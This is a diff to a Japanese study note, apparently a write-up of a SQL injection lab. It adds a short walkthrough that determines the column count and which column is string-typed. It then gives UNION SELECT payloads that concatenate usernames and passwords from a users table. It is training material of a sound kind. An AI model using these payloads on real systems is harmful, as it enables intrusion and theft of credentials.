@@ -359,6 +359,22 @@ administrator
 iebmd14w457mus3eddlg
 ```
 
+
+## lab
+
+
+カラム数と文字列型の場所を探してみると、
+カラム数は2個で、2個目が文字列型だった。
+```
+'union+select+null,'a'--
+```
+
+usernameとpasswrodというカラム名で、
+usersテーブルがあることは問題文に明示されているため、
+それぞれの文字列を連結すれば表示できた。
+```
+'union+select+null,username+||'~'||+password+from+users--
+```
 # Blind Injection
 
 ## Exploiting blind SQL injection by triggering conditional responses
